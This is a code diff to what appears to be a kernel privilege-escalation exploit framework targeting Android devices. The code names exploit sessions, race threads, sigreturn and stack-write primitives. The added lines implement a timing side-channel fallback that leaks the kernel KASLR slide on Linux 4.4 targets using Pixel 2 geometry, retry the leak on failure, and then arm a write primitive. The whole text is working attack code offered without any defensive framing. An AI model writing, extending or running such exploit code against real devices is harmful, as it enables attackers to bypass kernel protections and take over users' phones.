@@ -191,6 +191,7 @@ namespace lsprivilege::route::sigreturn_stack {
 #include "kernel/target.h"
 #include "race/threads.hpp"
 #include "route/sigreturn/kaslr_slide.h"
+#include "route/sigreturn/kaslr_timing.h"
 #include "route/select_stack_write.h"
 #include "session/exploit_session.hpp"
 #include "session/runtime_config.h"
@@ -1062,6 +1063,40 @@ namespace lsprivilege::route::sigreturn_stack {
             state().slide = *slide;
             store_runtime_state(session.profile, layout);
             pr_success("sigreturn slide=%016zx text_base=%016zx\n",
+                       static_cast<size_t>(state().slide),
+                       static_cast<size_t>(state().image_base));
+            return true;
+        }
+
+        if (target_is_linux_4_4()) {
+            pr_warning("sigreturn perf KASLR leak unavailable; using timing page-mapping chain\n");
+            const kernel::TargetAbiGeometry &abi = kernel::PIXEL2_ABI;
+            const sigreturn::TimingSlideConfig timing_config{
+                .image_text_base = static_cast<uintptr_t>(
+                        session.profile.image_text_base(kernel::KIMAGE_TEXT_BASE)),
+                .kaslr_align = layout.kaslr_align.value_or(0),
+                .mapped_prefix_slots = abi.kaslr_timing.mapped_prefix_slots,
+                .unmapped_hole_slots = abi.kaslr_timing.unmapped_hole_slots,
+                .mapped_suffix_slots = abi.kaslr_timing.mapped_suffix_slots,
+            };
+            bool leaked = false;
+            for (int32_t attempt = 1; attempt <= 2; attempt++) {
+                slide = sigreturn::leak_kaslr_slide_timing(timing_config);
+                if (slide) {
+                    leaked = true;
+                    break;
+                }
+                pr_warning("timing KASLR leak attempt %d failed; retrying\n",
+                           attempt);
+            }
+            if (!leaked) {
+                pr_error("timing KASLR leak failed\n");
+                return false;
+            }
+            state().use_select_primitive = true;
+            state().slide = *slide;
+            store_runtime_state(session.profile, layout);
+            pr_success("timing non-perf slide=%016zx text_base=%016zx\n",
                        static_cast<size_t>(state().slide),
                        static_cast<size_t>(state().image_base));
             return true;
